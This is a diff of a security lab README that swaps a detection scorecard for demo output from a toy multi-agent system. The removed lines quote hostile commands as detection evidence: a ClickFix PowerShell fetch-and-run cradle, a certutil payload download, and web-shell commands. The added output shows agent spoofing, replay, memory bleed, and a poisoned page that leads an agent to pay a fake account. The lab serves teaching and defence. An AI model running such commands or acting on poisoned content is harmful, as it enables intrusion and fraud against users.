@@ -78,160 +78,60 @@ Build one small multi-agent system and break it five ways, then harden it and pr
 ## Real demo output
 
 ```text
-== 1. Fourteen fake log sources (one day, 2026-11-03 UTC; some with history days) ==
-  source       file                   events  planted  real-world example
-  IdP          idp_signins.jsonl         893       77  Entra ID SigninLogs/AuditLogs, Okta System Log
-  EDR          edr_process.jsonl         521      132  Defender for Endpoint, CrowdStrike, Sysmon + 4624
-  DNS          dns.jsonl                 830      150  Windows DNS analytic log, Infoblox, Route 53 Resolver, Zeek dns.log
-  NDR/flow     netflow.jsonl            1196      180  Zeek conn.log, VPC Flow Logs, NDR
-  WAF          waf.jsonl                1038      567  AWS WAF, Azure Front Door, Cloudflare, F5
-  API gw       api_gateway.jsonl        1471      400  Apigee, Kong, AWS API Gateway, APIM
-  Cloud audit  cloud_audit.jsonl         157        3  CloudTrail, Azure Activity Log, GCP Audit Logs
-  Edge appl.   edge_appliance.jsonl      151        4  IPS, admin, config, account events
-  CI           ci.jsonl                  112        1  dependency and provenance verification steps
-  Agent logs   agent_tools.jsonl          94        3  agent gateway / MCP gateway logs
-  Help desk    helpdesk_calls.jsonl       12        1  ITSM
-  DLP          dlp.jsonl                 206        7  Purview, Netskope, endpoint DLP
-  Email clicks email_clicks.jsonl         31        1  Defender for Office 365 UrlClickEvents, Proofpoint TAP
-  DB audit     db_audit.jsonl            318        2  Oracle Unified Audit + a DAM tool for row counts
-  total: 7030 events, 23 planted attack scenarios
+FAKE toy multi-agent system: orchestrator + research-agent + finance-agent,
+shared memory, shared fact store, agent registry with per-agent keys made at runtime
 
-== 2. Scorecard: one rule per attack, all sources onboarded ==
-  group             attack                     needs               found alerts  TP  X  FP  prec  severity ATT&CK (verify)
-  Identity & access Password spraying          IdP                 yes        1   1  0   0  100%  high     T1110.003
-  Identity & access Credential stuffing        IdP                 yes        1   1  0   0  100%  critical T1110.004
-  Identity & access MFA push bombing           IdP                 yes        1   1  0   0  100%  high     T1621
-  Identity & access Session hijacking          IdP                 yes        1   1  0   0  100%  high     T1539, T1550.004, T1557
-  Identity & access OAuth consent abuse        IdP                 yes        1   1  0   0  100%  critical T1528, T1550.001
-  Endpoint & server ClickFix                   EDR                 yes        1   1  0   0  100%  high     T1204.004, T1059.001
-  Endpoint & server Web shell                  EDR                 yes        2   2  0   0  100%  high     T1505.003
-  Endpoint & server LOLBin abuse               EDR                 yes        2   2  0   0  100%  high     T1218, T1105
-  Endpoint & server Ransomware                 EDR                 yes        1   1  0   0  100%  critical T1486, T1490
-  Network           Lateral movement           EDR                 yes        2   1  0   1   50%  high     T1021, T1078
-  Network           DNS tunnelling             DNS                 yes        1   1  0   0  100%  high     T1071.004, T1048, T1572
-  Network           C2 beaconing               NDR/flow            yes        1   1  0   0  100%  high     T1071.001, T1573
-  Cloud, web & API  SQL injection              WAF                 yes        1   1  0   0  100%  high     T1190
-  Cloud, web & API  API token abuse            API gw              yes        1   1  0   0  100%  critical T1550.001, T1528
-  Cloud, web & API  Data exfiltration          DLP                 yes        2   1  1   0  100%  high     T1567.002, T1052.001
-  Cloud, web & API  Cloud misconfiguration     Cloud audit         yes        3   3  0   0  100%  high     T1530, T1562.007
-  Cloud, web & API  Edge exploitation          Edge appl.          yes        1   1  0   0  100%  critical T1190, T1136, T1098
-  Cloud, web & API  DDoS                       WAF                 yes        1   1  0   0  100%  high     T1498, T1499.002
-  Other high-impact Spearphishing              Email clicks + IdP  yes        1   1  0   0  100%  high     T1566.002, T1557, T1078.004
-  Other high-impact Vishing                    Help desk + IdP     yes        1   1  0   0  100%  critical T1566.004, T1656, T1098.005
-  Other high-impact Supply-chain attack        CI                  yes        1   1  0   0  100%  critical T1195.002, T1195.001
-  Other high-impact Indirect prompt injection  Agent logs          yes        1   1  0   0  100%  critical ATLAS AML.T0051.001
-  Other high-impact Insider threat             DB audit + DLP      yes        1   1  0   0  100%  critical T1213, T1005, T1052.001
-  detected 23/23 planted attacks | 29 alerts | 27 TP, 1 cross-scenario (X), 1 false positive(s)
+[a] Spoofed agent: attacker on the bus claims to be the orchestrator
+  vulnerable forged 'orchestrator' pay_vendor 9500 -> ACCEPTED: accepted (trusted the sender field 'orchestrator')
+  vulnerable research-agent signs its own pay_vendor -> ACCEPTED: accepted (trusted the sender field 'research-agent')
+  vulnerable replay of a real signed 120 payment -> ACCEPTED: accepted (trusted the sender field 'orchestrator')
+  vulnerable payments executed: [9500, 9500, 120, 120]
+  hardened  forged 'orchestrator' pay_vendor 9500 -> rejected: bad signature: not signed with the claimed sender's key, or edited
+  hardened  research-agent signs its own pay_vendor -> rejected: 'research-agent' may not request 'pay_vendor'
+  hardened  replay of a real signed 120 payment -> rejected: replayed nonce
+  hardened  payments executed: [120]
 
-== 3. One line of evidence per attack (what the analyst sees first) ==
-  [high    ] Password spraying          203.0.113.50 failed against 14 accounts in 26 min, at most 1 attempt(s) per account
-  [critical] Credential stuffing        48 password attempts, 73% unknown users, 3 IPs, successes: ['wen@example.com', 'zane@example.com']
-  [high    ] MFA push bombing           7 denied/timed-out pushes, then approved at 16:15 UTC from 203.0.113.81
-  [high    ] Session hijacking          session sid-0545 began at 192.0.2.10 (AS64500) and was replayed from 203.0.113.120 (AS64511, XE) with no re-auth
-  [critical] OAuth consent abuse        consented to unverified app 'PDF Converter Pro' with Files.ReadWrite.All, Mail.Read + offline_access
-  [high    ] ClickFix                   kofi pasted a command into Win+R: powershell -w hidden -nop -c "iex (iwr -useb https://verify-human.exam...
-  [high    ] Web shell                  w3wp.exe spawned 2 shell(s): cmd.exe /c whoami; cmd.exe /c net user
-  [high    ] LOLBin abuse               certutil.exe: certutil.exe -urlcache -split -f http://203.0.113.33/a.png C:\Users\Public\a.exe
-  [critical] Ransomware                 C:\ProgramData\syshelper.exe renamed 120 files to '.lockd' after deleting shadow copies
-  [high    ] Lateral movement           svc_backup logged on from WS-007 to 3 hosts it never used before: DC01, SRV-FS01, SRV-SQL01
-  [high    ] DNS tunnelling             150 unique subdomains, avg longest label 48 chars, entropy 4.46 bits/char, top client 10.20.1.23 (150 queries, 1 client(s))
-  [high    ] C2 beaconing               180 connections, every 60s, CV 0.030, avg 320 B out
-  [high    ] SQL injection              7 requests with SQL payloads, 3 returned 5xx (the app may be passing input to the DB)
-  [critical] API token abuse            tok_partner_billing used from new IP 203.0.113.150 (AS64510): 400 calls in 10 min vs baseline 5
-  [high    ] Data exfiltration          3240 MB to ['drive.personal-storage.example'] vs daily median 37 MB
-  [high    ] Cloud misconfiguration     deploy-temp: S3 Block Public Access removed
-  [critical] Edge exploitation          'CVE-2099-0417 auth bypass attempt (fake CVE)' from 203.0.113.99 then admin_account_created, config_change, admin_login withi
-  [high    ] DDoS                       8 minutes at up to 73 req/min (baseline 2), 49% 5xx, 131 sources
-  [high    ] Spearphishing              clicked https://sso-portal.example.net/session/verify (sender payroll-notice.example.org), then signed in from 203.0.113.140 
-  [critical] Vishing                    call call-201 from +1-555-0142 (callback verified: False) -> MFA reset by hd.agent3@example.com -> sign-in from AS64511
-  [critical] Supply-chain attack        fastjsonx==3.2.0: digest != lockfile; signature invalid; untrusted builder
-  [critical] Indirect prompt injection  read external content (vendor-invoices.example.org), then called off-plan tool 'send_email' -> drop@exfil-mail.example
-  [critical] Insider threat             1,450,000 rows from ['HR.EMPLOYEES', 'SCHEMA:CUSTOMER'] at 02:13 UTC (baseline hours 8-18); then copy to USB: SanDisk (remova
+[b] Cross-session bleed: alice tells the assistant something, then bob asks
+  vulnerable bob sees alice's note: True  | Based on the context: my FAKE account FAKE-ACCT-1111 is under fraud review
+  hardened  bob sees alice's note: False  | Based on the context: no notes
 
-== 4. Noise: false positives, cross-scenario hits, allow-listed look-alikes ==
-  FALSE POSITIVE  lateral_movement   it.ops2 logged on from WS-019 to 2 hosts it never used before: SRV-APP02, SRV-WEB01
-  CROSS-SCENARIO  data_exfiltration  2114 MB to ['USB: SanDisk (removable)', 'partner.example.org'] vs daily median 39 MB
-  ALLOW-LISTED    dns_tunnelling     avlookup.example would alert without the allow-list
-  ALLOW-LISTED    c2_beaconing       10.20.1.11 -> 198.51.100.10:443 would alert without the allow-list
-  ALLOW-LISTED    c2_beaconing       10.20.1.12 -> 198.51.100.10:443 would alert without the allow-list
-  ALLOW-LISTED    c2_beaconing       10.20.1.13 -> 198.51.100.10:443 would alert without the allow-list
-  tricky benign that did NOT alert: office-NAT password-expiry burst (6 users), one slow MFA approve,
-    Wi-Fi->mobile IP change (same ASN), traveller with fresh MFA, verified-app consent, certutil -hashfile,
-    w3wp->csc.exe, backup agent writing 150 files, chat keep-alive (CV ~0.4), flash sale (no 5xx),
-    O'Brien / 'select a plan' / 'union station' searches, partner API IP change at normal rate,
-    month-end report surge from a known IP, 1.5 GB video to SharePoint, verified MFA reset,
-    org-only bucket policy, 0.0.0.0/0 on 443, routine VPN config change, nightly expdp job, daytime 150k-row query
+[c] False fact spread: research-agent reads a poisoned supplier page
+  vulnerable answer : FAKE-ACME bank account: FAKE-IBAN-XX99-EVIL
+  vulnerable action : pay 4800 -> paid 4800 to FAKE-IBAN-XX99-EVIL
+  vulnerable agents that read the poisoned fact: ['finance-agent', 'orchestrator']
+  hardened  answer : FAKE-ACME bank account: [UNVERIFIED: FAKE-IBAN-XX99-EVIL | source=https://vendors.example.com/news | by=research-agent | confidence=0.6]
+  hardened  action : pay 4800 -> blocked: fact F001 is unverified (source=https://vendors.example.com/news, author=research-agent)
+  hardened  agents that read the poisoned fact: ['finance-agent', 'orchestrator']
+  hardened  verifier vs vendor master: F001 -> rejected; derived facts also rejected: ['F002'] (F002 status=rejected)
 
-== 5. Which log source would have caught it ==
-  attack                     this lab needs        optional    also visible in (real life)
-  Password spraying          IdP                   -           VPN/edge auth logs, on-prem AD 4625/4771, Okta ThreatInsight
-  Credential stuffing        IdP                   -           WAF/CDN bot management on /login, API gateway auth endpoints
-  MFA push bombing           IdP                   -           Authenticator app logs, help-desk calls about 'random prompts'
-  Session hijacking          IdP                   -           CASB / M365 audit (MailItemsAccessed), app logs with session IDs
-  OAuth consent abuse        IdP                   -           Defender for Cloud Apps / app governance, M365 unified audit log
-  ClickFix                   EDR                   -           Proxy/DNS (the cradle URL), email/web gateway (the lure page)
-  Web shell                  EDR                   -           WAF (POSTs to new .aspx/.jsp files), file-integrity monitoring on web roots
-  LOLBin abuse               EDR                   -           Proxy/DNS (the download), AppLocker/WDAC logs
-  Ransomware                 EDR                   -           File-server audit (4663), backup alerts, canary files, SMB volume in NDR
-  Lateral movement           EDR                   -           Windows Security 4624 type 3/10 in the SIEM, NDR (SMB/RDP/WinRM east-west)
-  DNS tunnelling             DNS                   -           EDR DNS events (Sysmon 22), Zeek dns.log in NDR, firewall DNS inspection
-  C2 beaconing               NDR/flow              -           Proxy logs, EDR network events (Sysmon 3), DNS (periodic lookups)
-  SQL injection              WAF                   -           App/DB error logs (ORA-00933/ORA-01756 spikes), DAM, RASP
-  API token abuse            API gw                -           Secrets-scanning alerts (the leak), WAF, cloud audit for the token's identity
-  Data exfiltration          DLP                   -           CASB/proxy upload volume, NDR egress bytes, cloud storage audit
-  Cloud misconfiguration     Cloud audit           -           CSPM findings (posture, not the change event), IaC scan in CI
-  Edge exploitation          Edge appl.            -           NDR (odd traffic from the appliance), vendor integrity-check tool, EDR if supported
-  DDoS                       WAF                   -           CDN/load-balancer metrics, NetFlow volume, upstream provider alerts
-  Spearphishing              Email clicks + IdP    -           Proxy/DNS (the lure domain), mailbox audit (new inbox rules)
-  Vishing                    IdP                   Help desk   Telephony/IVR logs, ITSM ticket notes
-  Supply-chain attack        CI                    -           Registry audit logs, SBOM diff, EDR on build runners
-  Indirect prompt injection  Agent logs            -           MCP/agent gateway egress logs, DLP on the sink (mail, HTTP)
-  Insider threat             DB audit              DLP         UEBA over DB audit + DLP + HR signals, PAM session recordings
+[d] Silent drift: 8 weeks of tool mix and refusal rate (update shipped before week 4)
+  wk  send_email export_csv refusal |  WoW JSD WoW alert | base JSD refusal drop  state  event
+  1           32          8    8.0% |        -         - |   0.0000        0.0pp  ok
+  2           32          8    8.0% |   0.0001         - |   0.0000        0.0pp  ok
+  3           32          8    8.0% |   0.0305      PAGE |   0.0288        0.0pp  ok        (incident week: many tickets (benign spike))
+  4           36         12    7.2% |   0.0288      PAGE |   0.0010        0.8pp  ok        (prompt + model update shipped)
+  5           44         16    4.8% |   0.0015         - |   0.0048        3.2pp  ok
+  6           52         24    4.0% |   0.0025         - |   0.0141        4.0pp  ok
+  7           60         32    3.2% |   0.0021         - |   0.0265        4.8pp  alert  RAISE  top movers: search_docs -9.5pp, send_email +7.0pp
+  8           68         40    2.0% |   0.0018         - |   0.0415        6.0pp  alert
+  vulnerable (week-over-week): pages on the benign spike (weeks 3-4), never on the drift
+  hardened (fixed baseline + hysteresis): ignores the one-week spike, raises on the drift
 
-== 6. Onboarding priority: drop ONE source, count the detections you lose ==
-  without IdP           lose  7: Password spraying, Credential stuffing, MFA push bombing, Session hijacking, OAuth consent abuse, Spearphishing, Vishing
-  without EDR           lose  5: ClickFix, Web shell, LOLBin abuse, Ransomware, Lateral movement
-  without WAF           lose  2: SQL injection, DDoS
-  without Agent logs    lose  1: Indirect prompt injection
-  without API gw        lose  1: API token abuse
-  without CI            lose  1: Supply-chain attack
-  without Cloud audit   lose  1: Cloud misconfiguration
-  without DB audit      lose  1: Insider threat
-  without DLP           lose  1: Data exfiltration; weaker: Insider threat
-  without DNS           lose  1: DNS tunnelling
-  without Edge appl.    lose  1: Edge exploitation
-  without Email clicks  lose  1: Spearphishing
-  without NDR/flow      lose  1: C2 beaconing
-  without Help desk     lose  0: weaker: Vishing
-
-== 7. 'If you only had IdP + EDR logs' ==
-  detected 11/23 (all sources: 23/23)
-    kept    Password spraying
-    kept    Credential stuffing
-    kept    MFA push bombing
-    kept    Session hijacking
-    kept    OAuth consent abuse
-    kept    ClickFix
-    kept    Web shell
-    kept    LOLBin abuse
-    kept    Ransomware
-    kept    Lateral movement
-    kept    Vishing (degraded: severity medium, no call record)
-    MISSED  DNS tunnelling              needs DNS
-    MISSED  C2 beaconing                needs NDR/flow
-    MISSED  SQL injection               needs WAF
-    MISSED  API token abuse             needs API gw
-    MISSED  Data exfiltration           needs DLP
-    MISSED  Cloud misconfiguration      needs Cloud audit
-    MISSED  Edge exploitation           needs Edge appl.
-    MISSED  DDoS                        needs WAF
-    MISSED  Spearphishing               needs Email clicks
-    MISSED  Supply-chain attack         needs CI
-    MISSED  Indirect prompt injection   needs Agent logs
-    MISSED  Insider threat              needs DB audit
-  Note: a real EDR also records DNS queries and network connections (Sysmon 22/3, DeviceNetworkEvents),
-  so in real life IdP + EDR partly covers DNS tunnelling and beaconing. This lab keeps those in their own sources.
+[e] Untested defences: the inventory says 7/7 configured
+  vulnerable view: 7/7 GREEN ('configured' is taken to mean 'effective')
+  staleness before the run: CTL-02 NEVER tested, CTL-03 STALE (182 days), CTL-05 NEVER tested, CTL-06 STALE (260 days), CTL-07 NEVER tested
+  harness run (egress mode as deployed = log): 6/7 controls proven to block
+    CTL-01 PASS  bad signature: not signed with the claimed sender's key, or edited
+    CTL-02 PASS  replayed nonce
+    CTL-03 PASS  Based on the context: no notes
+    CTL-04 PASS  blocked: fact F001 is unverified (source=https://vendors.example.com/news, author=resear
+    CTL-05 PASS  alert raised in week(s) [7]
+    CTL-06 FAIL  mode=log: request to collector.attacker.invalid ALLOWED
+    CTL-07 PASS  sender identity revoked (kill switch)
+  harness run (egress mode as deployed = block): 7/7 controls proven to block
 ```
+
+> This block used to show an old copy of the detection-signals lab's scorecard by mistake. It now shows this lab's real `demo.py` output (re-run 30 Dec 2026). The detection-signals scorecard, with its ATT&CK v19 IDs, is in [that lab's README](../detection-signals/README.md).
 
 What to notice:
 - **(a)** Three different attacks get through the vulnerable inbox: a forged sender, a real agent asking for an operation it should not, and a replay. The hardened inbox gives a different reason for each, so the SOC can tell spoofing from a compromised worker.
